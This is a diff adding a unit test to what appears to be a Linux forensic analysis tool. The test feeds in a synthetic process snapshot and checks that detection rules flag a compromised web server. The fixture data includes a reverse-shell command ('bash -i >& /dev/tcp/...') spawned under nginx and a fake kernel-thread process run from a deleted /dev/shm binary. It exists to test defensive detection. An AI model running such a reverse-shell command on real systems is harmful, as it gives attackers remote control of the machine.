@@ -36,6 +36,31 @@ class Linux(_td.Documents):
         ts, rep = self._go(b"root:x:0:0:root:/root:/bin/bash\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\nalice:x:1000:1000::/home/alice:/bin/bash\n")
         self.assertEqual([f for f in rep["findings"] if f["rule"]], [])
 
+    def test_process_list_snapshot(self):
+        import json
+
+        def pr(pid, ppid, name, argv, exe, start, uid=33):
+            return {"pid": pid, "ppid": ppid, "uid": uid, "name": name, "state": "S", "start_time": start, "exe": exe, "exe_error": None, "cwd": "/",
+                    "cmdline": argv, "cmdline_truncated": False}
+        snap = {"format": "argus.process_list/1", "host": "web1", "taken_at": "2026-12-01T10:00:00Z", "boot_time": "2026-11-30T00:00:00Z", "euid": 0,
+                "truncated": False, "errors": [],
+                "processes": [pr(1, 0, "systemd", ["/sbin/init"], "/usr/lib/systemd/systemd", "2026-11-30T00:00:01Z", 0),
+                              pr(812, 1, "nginx", ["nginx: worker"], "/usr/sbin/nginx", "2026-11-30T00:00:05Z"),
+                              pr(900, 812, "sh", ["sh", "-c", "bash -i >& /dev/tcp/198.51.100.4/443 0>&1"], "/usr/bin/dash", "2026-12-01T09:58:00Z"),
+                              pr(901, 900, "kworker", ["[kworker/0:2]", "--token", "TOPSECRET1"], "/dev/shm/.k (deleted)", "2026-12-01T09:58:30Z")]}
+        ts, rep = self._go(json.dumps(snap).encode())
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "process_list")
+        self.assertEqual(ts["e0.authlog"]["state"], "completed")
+        rules = sorted(f["rule"] for f in rep["findings"] if f["rule"])
+        self.assertEqual(rules, ["proc_deleted_executable", "proc_kernel_thread_masquerade", "proc_shell_under_service", "proc_suspicious_cmdline",
+                                 "proc_world_writable_executable"])
+        sh = next(f for f in rep["findings"] if f["rule"] == "proc_shell_under_service")
+        self.assertEqual(sh["basis"][0]["locator"], "pid 900")
+        self.assertIn("'nginx'", sh["title"])
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        self.assertNotIn("TOPSECRET1", repr(rep))
+        self.assertEqual(len([e for e in rep["timeline"] if e["kind"] == "proc.start"]), 4)
+
 
 if __name__ == "__main__":
     unittest.main()
